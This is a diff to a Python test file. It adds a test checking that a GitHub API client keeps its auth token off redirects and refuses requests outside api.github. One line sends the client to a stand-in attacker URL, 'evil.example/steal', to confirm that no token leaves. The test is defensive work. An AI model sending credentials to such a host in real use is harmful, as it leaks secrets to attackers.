@@ -11,6 +11,7 @@ import pytest
 
 from auditor.agent_pack import AgentCodingPack, list_packs, load_pack
 from auditor.bombadil import (
+    BombadilError,
     GitHub,
     Mirror,
     RunOutcome,
@@ -422,3 +423,26 @@ def test_pre_merge_review_unnamed_leak_step_worst_status_and_scan_metrics(quiet,
         assert scans == {("scan-1", "other")}
         (run,) = history_replay.load_runs(s)
         assert {f["source"] for f in run.findings} == {"llm"}
+
+
+class _Resp(io.BytesIO):
+    def __enter__(self):
+        return self
+
+    def __exit__(self, *exc):
+        return False
+
+
+def test_github_get_token_never_follows_a_redirect_or_leaves_api_github(monkeypatch: pytest.MonkeyPatch):
+    from auditor import bombadil
+
+    sent: list = []
+    monkeypatch.setattr(bombadil.http_open, "urlopen", lambda req, timeout=0: sent.append(req) or _Resp(b"{}"))
+    gh = GitHub(token="secret-token")
+    gh.get("/repos/o/r/actions/runs")
+    (req,) = sent
+    assert req.unredirected_hdrs.get("Authorization") == "Bearer secret-token"
+    assert "Authorization" not in req.headers  # ordinary headers are copied onto a redirect
+    with pytest.raises(BombadilError):
+        gh.get("https://evil.example/steal")
+    assert len(sent) == 1
